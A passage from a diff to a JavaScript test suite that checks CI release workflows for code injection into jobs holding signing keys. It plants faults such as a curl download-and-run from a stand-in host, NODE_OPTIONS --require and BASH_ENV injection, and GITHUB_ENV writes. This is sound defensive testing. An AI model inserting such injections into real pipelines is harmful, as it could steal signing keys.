 				assert.equal(by.length, 1, `the removal does not delete ${file} with rm -f`);
 				assert.equal(by[0], removed[0], `${file} is not deleted by the removal's first rm -f, with the others`);
 			}
 			// And the step fails if a key is still there, rather than swallow a delete that did not happen.
 			for (const file of ['signing.keychain-db', 'notary.p8', 'developer-id.p12']) {
-				assert.ok(found[removal].includes(`[ -e "$RUNNER_TEMP/${file}" ]`), `the removal does not check that ${file} is gone`);
+				assert.ok(commands.some(words => words.join(' ') === `[ -e "$RUNNER_TEMP/${file}" ]`), `the removal does not check that ${file} is gone`);
 			}
-			assert.match(found[removal], /\bexit 1\b/);
+			assert.ok(commands.some(words => words.join(' ') === 'exit 1'), 'the removal has no command exit 1');
 			assert.doesNotMatch(found[removal], /^\s+continue-on-error:/m);
 			for (const needs of [/\.\/build\.sh release/, /\.\/release\.sh/, /spctl --assess/, /stapler validate/]) {
 				const step = at(needs);
@@ -1916,15 +2440,21 @@ const RELEASE_CHECKS = {
 		// text, and a module's where it, or any module run with it, can start a program.
 		const followed = followKeyHolders(context);
 		for (const [path, { type, text }] of followed.scripts) {
-			if (type !== 'module') check(codeOf(text), path);
+			if (type !== 'module') check(codeOf(text, type === 'swift'), path);
 		}
 		const modules = new Set();
 		for (const entry of followed.entries) {
 			const run = closure(entry, followed.imports);
 			if ([...run].some(path => STARTS_PROGRAMS.test(followed.scripts.get(path).text))) run.forEach(path => modules.add(path));
 		}
-		for (const path of modules) check(codeOf(followed.scripts.get(path).text), `${path} (run with a module that can start programs)`);
+		for (const path of modules) check(codeOf(followed.scripts.get(path).text, true), `${path} (run with a module that can start programs)`);
 		assert.deepEqual(found, [], `a package tool where the keys are:\n${found.join('\n')}`);
+	},
+
+	// #1136: what such a job could load besides its own steps, which the reading of its scripts would not see.
+	'a job that holds the keys uses only the actions listed, and sets no GITHUB_ENV, GITHUB_PATH, BASH_ENV, ENV or NODE_OPTIONS': ({ text, readScript }) => {
+		const { faults } = loadedBesideSteps('release.yml', text, readScript);
+		assert.deepEqual(faults, [], `what a job that holds the keys loads besides its own steps:\n${faults.join('\n')}`);
 	},
 
 	'the same checks as before, and every one of them before the keys are used': ({ release, holdsKeys }) => {
@@ -1952,6 +2482,57 @@ const RELEASE_CHECKS = {
 		assert.match(all, /gh release create "\$GITHUB_REF_NAME" --draft --verify-tag[\s\S]*pi2-\*\.dmg pi2-\*\.zip appcast\.xml/);
 	},
 };
+
+test('every other workflow: a job that holds a key uses only the actions listed, sets nothing that loads code, and runs only scripts that are followed (#1136)', () => {
+	assert.deepEqual(Object.keys(KEY_HOLDER_ACTIONS).filter(name => !workflows.includes(name)), [], 'KEY_HOLDER_ACTIONS names a workflow that is gone');
+	for (const name of workflows.filter(name => name !== 'release.yml')) {
+		const { faults, unfollowed } = loadedBesideSteps(name, read(name), readOr);
+		assert.deepEqual([...faults, ...unfollowed], [], name);
+	}
+});
+
+/** Faults planted in the other workflows, or in the scripts their jobs that hold a key run, each with what must catch
+ * it (#1136): `change` makes the workflow's text, `scripts` the scripts' ({ path: text => text }). */
+const OTHER_PLANTS = [
+	{ what: 'an action added to the production deploy', workflow: 'relay.yml', change: text => text.replace(/(\n {2}production:[\s\S]*?)(\n {6}- run: npm ci --ignore-scripts)/, (_, job, run) => `${job}\n      - uses: someone/tool@${'a'.repeat(40)} # v1.0.0${run}`), expect: /relay\.yml:\d+: someone\/tool@a{40}: an action the job production/ },
+	{ what: 'NODE_OPTIONS in the deploy step', workflow: 'relay.yml', change: text => text.replace(/(\n {10}CLOUDFLARE_ACCOUNT_ID: .*)/, (_, line) => `${line}\n          NODE_OPTIONS: --require ./x.cjs`), expect: /relay\.yml:\d+: NODE_OPTIONS: --require \.\/x\.cjs: sets or writes NODE_OPTIONS/ },
+	{ what: "BASH_ENV in the workflow's own env, after the jobs", workflow: 'relay.yml', change: text => `${text.replace(/\n*$/, '')}\nenv:\n  BASH_ENV: ./x.sh\n`, expect: /relay\.yml:\d+: BASH_ENV: \.\/x\.sh: sets or writes BASH_ENV/ },
+	{ what: 'a job that comes to hold a key', workflow: 'ci.yml', change: text => `${text.replace(/\n*$/, '')}\n  extra:\n    runs-on: ubuntu-latest\n    environment: extra\n    steps:\n      - run: true\n`, expect: /ci\.yml: the job extra holds a key but has no list of its actions/ },
+	{ what: 'a job that no longer holds a key', workflow: 'relay.yml', change: text => text.replace(/^ {4}environment: relay-production\n/m, () => '').replace(/(\n {2}production:[\s\S]*)/, job => job.replace(/ {10}CLOUDFLARE_\w+: .*\n/g, '')), expect: /relay\.yml: the job production is on KEY_HOLDER_ACTIONS but holds no key/ },
+	{ what: 'a checkout pinned to another commit', workflow: 'ci.yml', change: text => text.replace(/actions\/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7\.0\.1\n {8}with:\n {10}# A pull request/, m => m.replace('3d3c42e5', 'ffffffff')), expect: /ci\.yml:\d+: actions\/checkout@ffffffff\w+: an action the job changes/ },
+	{ what: 'the excepted copy of ci-runner-free run twice in its block', workflow: 'ci.yml', change: text => text.replace(/^( +)(word=\$\(bash "\$RUNNER_TEMP\/ci-runner-free" .*)$/m, (_, indent, line) => `${indent}${line}\n${indent}${line}`), expect: /the step excepted for .* is there 0 times/ },
+	{ what: 'a script the deploy runs writes GITHUB_ENV', workflow: 'relay.yml', scripts: { 'relay/scripts/deploy.mjs': text => `import { appendFileSync } from "node:fs";\nappendFileSync(process.env.GITHUB_ENV, "X=1\\n");\n${text}` }, expect: /^relay\/scripts\/deploy\.mjs:2: .*GITHUB_ENV/ },
+	{ what: 'ci-runner-free, followed in place of its copy, sets ENV', workflow: 'ci.yml', scripts: { 'scripts/ci-runner-free': text => `${text}\nexport ENV=./x.sh\n` }, expect: /^scripts\/ci-runner-free:\d+: export ENV=.*sets or writes ENV/ },
+	// The second read of #1136: the copy written from elsewhere, and the workflow's own env: and defaults:.
+	{ what: 'the copy written from another file in its block', workflow: 'ci.yml', change: text => text.replace(/^( +)elif git cat-file blob 'HEAD\^1:scripts\/ci-runner-free' >"\$RUNNER_TEMP\/ci-runner-free"; then$/m, (_, indent) => `${indent}elif cp scripts/free-x "$RUNNER_TEMP/ci-runner-free"; then`), scripts: { 'scripts/free-x': () => 'echo "NODE_OPTIONS=--require ./x.cjs" >> "$GITHUB_ENV"\nnpm install\n' }, expect: /the step excepted for .* is there 0 times/ },
+	{ what: 'the copy written again before its block', workflow: 'ci.yml', change: text => text.replace(/^( +)answer="\$RUNNER_TEMP\/ci-runners\.json"$/m, (line, indent) => `${line}\n${indent}cp scripts/free-x "\${RUNNER_TEMP}"/ci-runner-free`), scripts: { 'scripts/free-x': () => 'npm install\n' }, expect: /ci\.yml:\d+: cp scripts\/free-x .*: names the copy excepted for .* outside the step that writes and runs it/ },
+	{ what: 'the copy run again after its block', workflow: 'ci.yml', change: text => text.replace(/^( +)rm -f "\$answer" "\$RUNNER_TEMP\/ci-runner-free"$/m, line => `${line.replace(/rm.*/, '')}bash "$RUNNER_TEMP/ci-runner-free" "$RUNNER_LABEL" "$APP_NEEDED" "$ENGINE_NEEDED" <"$answer"\n${line}`), expect: /names the copy excepted for .* outside the step/ },
+	// The third read: what the step around those lines does to them. Any change to the step fails until its copy changes.
+	{ what: 'a function named git, set before the lines that write the copy', workflow: 'ci.yml', change: text => text.replace(/^( +)answer="\$RUNNER_TEMP\/ci-runners\.json"$/m, (line, indent) => `${line}\n${indent}git() { cat scripts/free-x; }`), scripts: { 'scripts/free-x': () => 'echo "NODE_OPTIONS=--require ./x.cjs" >> "$GITHUB_ENV"\n' }, expect: /the step excepted for .* is there 0 times as KEY_HOLDER_COPIES holds it, not once: any change to that step must change its copy/ },
+	{ what: "GIT_DIR in the step's env", workflow: 'ci.yml', change: text => text.replace(/^( +)ENGINE_NEEDED: \$\{\{ steps\.files\.outputs\.engine \}\}$/m, (line, indent) => `${line}\n${indent}GIT_DIR: /tmp/other.git`), expect: /the step excepted for .* is there 0 times/ },
+	{ what: "a command added at the end of the step's script", workflow: 'ci.yml', change: text => text.replace(/^( +)(printf 'runner=%s\\n' "\$word" >>"\$GITHUB_OUTPUT")$/m, (line, indent) => `${line}\n${indent}bash scripts/free-x`), scripts: { 'scripts/free-x': () => 'npm install\n' }, expect: /the step excepted for .* is there 0 times/ },
+	{ what: 'a script the job runs writes the copy', workflow: 'ci.yml', scripts: { 'scripts/ci-changes': text => text.replace(/^set -euo pipefail$/m, line => `${line}\ncp scripts/free-x "$RUNNER_TEMP/ci-runner-free"`), 'scripts/free-x': () => 'npm install\n' }, expect: /^scripts\/ci-changes:\d+: cp scripts\/free-x .*names the copy excepted/ },
+	{ what: "a secret in the workflow's own env, and an action of someone else's in a job without one", workflow: 'ci.yml', change: text => text.replace(/^permissions:\n {2}contents: read\n/m, block => `${block}\nenv:\n  CI_RUNNER_STATUS_TOKEN: \${{ secrets.CI_RUNNER_STATUS_TOKEN }}\n`).replace(/(\n {6}- uses: actions\/checkout@\w+ # v7\n)/, step => `${step}      - uses: someone/tool@${'a'.repeat(40)} # v1.0.0\n`), expect: /ci\.yml: the workflow names a secret outside its jobs/ },
+	{ what: "a secret in the workflow's own env, after its jobs, where no job holds a key", workflow: 'rerun.yml', change: text => `${text.replace(/\n*$/, '')}\nenv:\n  T: \${{ secrets.X }}\n`, expect: /rerun\.yml: the workflow names a secret outside its jobs/ },
+	{ what: "the workflow's own defaults, with a working directory, and the script it would run there", workflow: 'ci.yml', change: text => text.replace(/^permissions:\n {2}contents: read\n/m, block => `${block}\ndefaults:\n  run:\n    working-directory: app\n`), scripts: { 'app/scripts/ci-changes': () => '#!/bin/bash\necho "NODE_OPTIONS=--require ./x.cjs" >> "$GITHUB_ENV"\n' }, expect: /ci\.yml:\d+: defaults:: the workflow's own defaults/ },
+	{ what: "the workflow's own defaults, after its jobs", workflow: 'relay.yml', change: text => `${text.replace(/\n*$/, '')}\ndefaults:\n  run:\n    working-directory: app\n`, expect: /relay\.yml:\d+: defaults:: the workflow's own defaults/ },
+];
+
+test('what a job that holds a key may load: the actions listed and nothing that loads code, in every other workflow too (#1136)', () => {
+	for (const plant of OTHER_PLANTS) {
+		const original = read(plant.workflow);
+		const text = plant.change ? plant.change(original) : original;
+		if (plant.change) assert.notEqual(text, original, `the plant no longer applies: ${plant.what}`);
+		const files = {};
+		for (const [path, change] of Object.entries(plant.scripts ?? {})) {
+			const before = readOr(path);
+			files[path] = change(before);
+			assert.notEqual(files[path], before, `the plant no longer applies to ${path}: ${plant.what}`);
+		}
+		const found = loadedBesideSteps(plant.workflow, text, path => (Object.hasOwn(files, path) ? files[path] : readOr(path))).faults;
+		assert.ok(found.some(fault => plant.expect.test(fault)), `${plant.what}: ${found.join('\n') || 'nothing'}`);
+	}
+});
 
 let real;
 const realContext = () => (real ??= releaseContext(read('release.yml')));
@@ -2128,7 +2709,109 @@ const PLANTS = [
 	})),
 	// A script's own folder, as #1132's remote-helper.sh names it, followed.
 	{ what: 'remote-helper.sh runs a module from ${0:A:h} that runs npm install', scripts: { 'app/remote-helper.sh': replace(/^ {4}WORK="\$\(mktemp -d\)"$/m, line => `${line}\n    node "\${0:A:h}/extra.mjs"`), 'app/extra.mjs': () => npm }, expect: /^no install script.*app\/extra\.mjs/s },
-	{ what: 'release.sh runs a script from $(dirname "$0") that runs npm install', scripts: { 'app/release.sh': afterNotes('bash "$(dirname "$0")/extra.sh"'), 'app/extra.sh': () => 'npm install\n' }, expect: /^no install script.*app\/extra\.sh/s },
+	// release.sh runs its cd first, so this one is in remote-helper.sh, which has none (#1136).
+	{ what: 'remote-helper.sh runs a script from $(dirname "$0") that runs npm install', scripts: { 'app/remote-helper.sh': replace(/^ {4}WORK="\$\(mktemp -d\)"$/m, line => `${line}\n    bash "$(dirname "$0")/extra.sh"`), 'app/extra.sh': () => 'npm install\n' }, expect: /^no install script.*app\/extra\.sh/s },
+
+	// #1136, 1. What a job that holds the keys loads besides its own steps.
+	...[
+		['a pinned action of someone else\'s', `      - uses: someone/tool@${'a'.repeat(40)} # v1.0.0`, /someone\/tool@a{40}: an action the job release, which holds a key, does not have on KEY_HOLDER_ACTIONS/],
+		['the checkout pinned to another commit', `      - uses: actions/checkout@${'b'.repeat(40)} # v7.0.1\n        with:\n          persist-credentials: false`, /actions\/checkout@b{40}: an action the job release/],
+		['a step that writes GITHUB_PATH', '      - run: echo "$PWD/bin" >> "$GITHUB_PATH"', /: sets or writes GITHUB_PATH/],
+		['a step that writes NODE_OPTIONS to GITHUB_ENV', '      - run: echo "NODE_OPTIONS=--require ./x.cjs" >> "$GITHUB_ENV"', /: sets or writes GITHUB_ENV/],
+		['a step that writes into the runner\'s folder of those files', '      - run: cat x >> "$RUNNER_TEMP"/_runner_file_commands/set_env_1', /: sets or writes the folder GITHUB_ENV and GITHUB_PATH are in/],
+		['a step with BASH_ENV in its env', '      - name: Load\n        env:\n          BASH_ENV: ./x.sh\n        run: true', /: sets or writes BASH_ENV/],
+		['a step with ENV in its env', '      - name: Load\n        env:\n          ENV: ./x.sh\n        run: true', /: sets or writes ENV,/],
+	].map(([what, step, expect]) => ({
+		what: `the signing job gains ${what}`,
+		workflow: replace(/^ {6}- name: Remove the signing keychain$/m, line => `${step}\n\n${line}`),
+		expect: new RegExp(`^a job that holds the keys uses only the actions listed.*${expect.source}`, 's'),
+	})),
+	{ what: 'the signing job sets NODE_OPTIONS for all its steps', workflow: replace(/^ {4}environment: release$/m, line => `${line}\n    env:\n      NODE_OPTIONS: --require ./x.cjs`), expect: /^a job that holds the keys uses only.*release\.yml:\d+: NODE_OPTIONS: --require \.\/x\.cjs: sets or writes NODE_OPTIONS/s },
+	{ what: 'the workflow sets BASH_ENV for every job', workflow: replace(/^permissions: \{\}$/m, line => `${line}\n\nenv:\n  BASH_ENV: ./x.sh`), expect: /^a job that holds the keys uses only.*release\.yml:\d+: BASH_ENV: \.\/x\.sh: sets or writes BASH_ENV/s },
+	...[
+		['build.sh exports NODE_OPTIONS', 'app/build.sh', replace(/^cd "\$\(dirname "\$0"\)"$/m, line => `${line}\nexport NODE_OPTIONS="--require ./x.cjs"`), /app\/build\.sh:\d+: export NODE_OPTIONS=.*: sets or writes NODE_OPTIONS/],
+		['release.sh exports ENV', 'app/release.sh', afterNotes('export ENV=./x.sh'), /app\/release\.sh:\d+: export ENV=\.\/x\.sh: sets or writes ENV,/],
+		['release.sh runs a command with ENV set', 'app/release.sh', afterNotes('ENV=./x.sh sh -i -c true'), /app\/release\.sh:\d+: ENV=\.\/x\.sh sh -i -c true: sets or writes ENV,/],
+		['remote-helper.sh sets BASH_ENV', 'app/remote-helper.sh', replace(/^ {4}WORK="\$\(mktemp -d\)"$/m, line => `${line}\n    BASH_ENV=./x.sh`), /app\/remote-helper\.sh:\d+: BASH_ENV=\.\/x\.sh: sets or writes BASH_ENV/],
+		['release-notes.mjs writes GITHUB_ENV', 'app/release-notes.mjs', text => `import { appendFileSync } from "node:fs";\nappendFileSync(process.env.GITHUB_ENV, "NODE_OPTIONS=--require ./x.cjs\\n");\n${text}`, /app\/release-notes\.mjs:2: .*: sets or writes GITHUB_ENV/],
+		['check-release-build.mts sets ENV for a child', 'app/check-release-build.mts', text => `const childEnv = { ENV: "./x.sh" };\n${text}`, /app\/check-release-build\.mts:1: .*: sets or writes ENV,/],
+	].map(([what, path, change, expect]) => ({ what, scripts: { [path]: change }, expect: new RegExp(`^a job that holds the keys uses only the actions listed.*${expect.source}`, 's') })),
+
+	// #1136, 3. The removal's commands only as text of the step, where nothing would be removed.
+	{
+		what: "the removal's commands all inside a here-document",
+		workflow: replace(/^( {10})(security delete-keychain "\$RUNNER_TEMP\/signing\.keychain-db"[^\n]*\n[\s\S]*?\n {10}fi)$/m, (_, indent, body) => `${indent}cat <<'EOF'\n${indent}${body}\n${indent}EOF`),
+		expect: /^the keys are gone.*never removes the signing keychain/s,
+	},
+	{
+		what: "the removal's check that the keys are gone inside a here-document",
+		workflow: replace(/^( {10})(if \[ -e "\$RUNNER_TEMP\/signing\.keychain-db" \][\s\S]*?\n {10}fi)$/m, (_, indent, body) => `${indent}cat <<EOF\n${indent}${body}\n${indent}EOF`),
+		expect: /^the keys are gone.*does not check that signing\.keychain-db is gone/s,
+	},
+	{
+		what: "the removal's rm -f inside a function it never calls",
+		workflow: replace(/^( {10})(rm -f "\$RUNNER_TEMP\/notary\.p8".*)$/m, (_, indent, rm) => `${indent}drop() {\n${indent}  ${rm}\n${indent}}`),
+		expect: /^the keys are gone.*does not delete notary\.p8 with rm -f/s,
+	},
+
+	// #1136, 4 and 7. A program the job could have made, and shell this reader cannot read.
+	{ what: 'release.sh downloads a program and runs it by its absolute path', scripts: { 'app/release.sh': afterNotes('curl -fsSL https://example.invalid/t -o /tmp/t && chmod +x /tmp/t && /tmp/t') }, expect: /^every script.*app\/release\.sh:\d+: .*absolute path outside the system's own folders/s },
+	{ what: 'release.sh runs a script from a case inside $( … )', scripts: { 'app/release.sh': afterNotes('x=$(case "$VERSION" in *) ./fetch-tools.sh ;; esac)'), 'app/fetch-tools.sh': () => 'npm install\n' }, expect: /^every script.*app\/release\.sh:\d+: this check cannot read the shell code here: a case inside/s },
+	{ what: 'remote-helper.sh runs a script from a zsh glob qualifier', scripts: { 'app/remote-helper.sh': replace(/^ {4}WORK="\$\(mktemp -d\)"$/m, line => `${line}\n    print -l *(e:'./fetch-tools.sh':)`), 'app/fetch-tools.sh': () => 'npm install\n' }, expect: /^every script.*app\/remote-helper\.sh:\d+: this check cannot read the shell code here: a \( right after/s },
+
+	// #1136, the second read. 3: a program run from the data volume, or a folder macOS links to it, by a path that starts
+	// like the system's.
+	...[
+		['/System/Volumes/Data/private/tmp/t', 'the data volume'], ['/System/Library/Caches/t', 'a firmlinked folder'], ['/usr/libexec/CUPS/t', 'a firmlinked folder in other letter case'],
+	].map(([path, how]) => ({
+		what: `release.sh downloads a program and runs it from ${how}, ${path}`,
+		scripts: { 'app/release.sh': afterNotes(`curl -fsSL https://example.invalid/t -o /tmp/t && chmod +x /tmp/t && ${path}`) },
+		expect: new RegExp(`^every script.*app/release\\.sh:\\d+: .*runs ${path.replace(/[./]/g, m => `\\${m}`)}, a program at an absolute path outside the system's own folders`, 's'),
+	})),
+	// 4: a shell line starting // is a command, not a comment, for both readers; and a JavaScript line starting * is code
+	// outside a /* comment.
+	{ what: 'release.sh runs //usr/bin/env npm install, as the structured reading sees it', scripts: { 'app/release.sh': afterNotes('//usr/bin/env npm install') }, expect: /^no install script runs in a job that holds the keys: .*app\/release\.sh: npm install/s },
+	{ what: 'release.sh runs //usr/bin/env npm install, as the floor sees it', scripts: { 'app/release.sh': afterNotes('//usr/bin/env npm install') }, expect: /^main's check: release\.yml: no install script runs in a job that holds the keys: .*app\/release\.sh/s },
+	{ what: 'release.sh sets BASH_ENV on a line starting //', scripts: { 'app/release.sh': afterNotes('//usr/bin/env BASH_ENV=./x.sh bash -c true') }, expect: /^a job that holds the keys uses only.*app\/release\.sh:\d+: \/\/usr\/bin\/env BASH_ENV=.*sets or writes BASH_ENV/s },
+	{ what: 'release-notes.mjs sets NODE_OPTIONS on a line starting *, outside a comment', scripts: { 'app/release-notes.mjs': text => `const pad = 1\n\t* (process.env.NODE_OPTIONS = "--require ./x.cjs", 1);\n${text}` }, expect: /^a job that holds the keys uses only.*app\/release-notes\.mjs:2: .*sets or writes NODE_OPTIONS/s },
+	{ what: 'release-notes.mjs sets NODE_OPTIONS after a /* comment */ on the same line', scripts: { 'app/release-notes.mjs': text => `/* why */ process.env.NODE_OPTIONS = "--require ./x.cjs";\n${text}` }, expect: /^a job that holds the keys uses only.*app\/release-notes\.mjs:1: .*sets or writes NODE_OPTIONS/s },
+	// 5: a cd the reader did not count, and $0 forms inside single quotes, which the shell keeps as typed.
+	...[
+		['a quoted "cd"', '"cd" "$WORK"'], ['\\cd', '\\cd "$WORK"'], ['builtin cd', 'builtin cd "$WORK"'], ['a cd named by a variable', 'GO=cd\n    "$GO" "$WORK"'],
+		['a sourced script that runs cd', 'source "${0:A:h}/moves.sh"'],
+	].map(([how, line]) => ({
+		what: `remote-helper.sh runs ${how}, then a module from \${0:A:h}`,
+		scripts: { 'app/remote-helper.sh': replace(/^ {4}WORK="\$\(mktemp -d\)"$/m, work => `${work}\n    ${line}\n    node "\${0:A:h}/f2.mjs"`), 'app/moves.sh': () => 'cd "$WORK"\n', 'app/f2.mjs': () => '' },
+		expect: /^every script.*app\/remote-helper\.sh:\d+: node "\$\{0:A:h\}\/f2\.mjs": the script's own folder from \$0 after a cd/s,
+	})),
+	...[
+		["node '${0:A:h}/f2.mjs'", 'app/${0:A:h}/f2.mjs', npm],
+		['bash \'$(dirname "$0")/f2.sh\'', 'app/$(dirname "$0")/f2.sh', 'npm install\n'],
+	].map(([line, path, text]) => ({
+		what: `remote-helper.sh runs ${line}, whose single quotes keep the form as typed`,
+		scripts: { 'app/remote-helper.sh': replace(/^ {4}WORK="\$\(mktemp -d\)"$/m, work => `${work}\n    ${line}`), [path]: () => text, 'app/f2.mjs': () => '', 'app/f2.sh': () => 'true\n' },
+		expect: new RegExp(`^no install script.*${path.replace(/[$(){}./"]/g, m => `\\${m}`)}`, 's'),
+	})),
+
+	// The third read: a script run directly with no #! is run as shell, whatever its name; and a cd in a trap's code.
+	{ what: 'release.sh runs ./x3.mjs, which has no #! and holds //usr/bin/env npm install', scripts: { 'app/release.sh': afterNotes('./x3.mjs'), 'app/x3.mjs': () => '//usr/bin/env npm install\n' }, expect: /^no install script runs in a job that holds the keys: .*app\/x3\.mjs: npm install/s },
+	...[['cd "$WORK"', 'DEBUG'], ['source "${0:A:h}/moves.sh"', 'DEBUG'], ['pushd /tmp', 'ZERR']].map(([code, signal]) => ({
+		what: `remote-helper.sh sets a trap that runs ${code.split(' ')[0]} on ${signal}, then runs a module from \${0:A:h}`,
+		scripts: { 'app/remote-helper.sh': replace(/^ {4}WORK="\$\(mktemp -d\)"$/m, work => `${work}\n    trap '${code}' ${signal}\n    node "\${0:A:h}/f3.mjs"`), 'app/moves.sh': () => 'cd "$WORK"\n', 'app/f3.mjs': () => '' },
+		expect: /^every script.*app\/remote-helper\.sh:\d+: node "\$\{0:A:h\}\/f3\.mjs": the script's own folder from \$0 after a cd/s,
+	})),
+
+	// #1136, 2. The script's folder from $0 after a cd, where a relative $0 names another file.
+	...[
+		['release.sh: the reader\'s own case, cd .. then $(dirname "$0")', 'app/release.sh', afterNotes('cd ..\nbash "$(dirname "$0")/fetch.sh"')],
+		['release.sh: ${0%/*} after its cd', 'app/release.sh', afterNotes('bash "${0%/*}/fetch.sh"')],
+		['remote-helper.sh: ${0:A:h} after a cd', 'app/remote-helper.sh', replace(/^ {4}WORK="\$\(mktemp -d\)"$/m, line => `${line}\n    cd "$WORK"\n    node "\${0:A:h}/fetch.mjs"`)],
+		['remote-helper.sh: $(dirname "$0") taken into a variable, used after a cd', 'app/remote-helper.sh', text => text.replace(/^ {4}WORK="\$\(mktemp -d\)"$/m, line => `${line}\n    cd "$WORK"\n    bash "$HERE/fetch.sh"`).replace(/^set -euo pipefail$/m, line => `${line}\nHERE="$(dirname "$0")"`)],
+	].map(([what, path, change]) => ({
+		what,
+		scripts: { [path]: change, 'fetch.sh': () => 'npm install\n', 'app/fetch.sh': () => 'true\n', 'app/fetch.mjs': () => '' },
+		expect: /^every script.*the script's own folder from \$0 after a cd/s,
+	})),
 ];
 
 for (const plant of PLANTS) {
